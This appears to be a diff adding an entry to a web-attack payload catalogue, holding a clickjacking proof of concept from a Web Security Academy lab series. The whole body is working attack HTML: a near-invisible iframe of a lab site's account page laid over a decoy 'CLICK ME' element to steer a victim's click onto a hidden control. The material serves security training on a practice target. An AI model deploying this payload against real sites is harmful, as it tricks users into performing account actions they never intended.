@@ -1,0 +1,19 @@
+id: wsa/clickjacking/lab-01/clickjacking-lab-01.html
+title: clickjacking-lab-01.html
+category: Payloads
+tool: null
+vuln_class: Clickjacking
+tags:
+- wsa
+- clickjacking
+- html
+source_repo: Web-Security-Academy-Series
+source_path: clickjacking/lab-01/clickjacking-lab-01.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/clickjacking/lab-01/clickjacking-lab-01.html
+source_license: GPL-3.0-or-later
+upstream_hash: 750a6e9fd914b8e9467ea8a8dd49152e564d0682ef188805d0d1619f1fb6d8ad
+ingest_hash: 2636c485def77e8ebca64cdfb426f0751944186e2e1ba44b41dd2151e39daaad
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# clickjacking-lab-01.html\n\n```html\n\n<style>\n    iframe {\n       position: relative;\n       width: 1000px;\n       height: 1000px;\n       opacity: 0.000001;\n       z-index: 2;\n }\n \n   div {\n     position: absolute;\n     top: 515px;\n     left: 50px;\n     z-index: 1;\n }\n </style>\n \n <div>CLICK ME</div>\n \n <iframe src=\"https://0a8500ae0457ea36c115263200550013.web-security-academy.net/my-account\"></iframe>\n```"
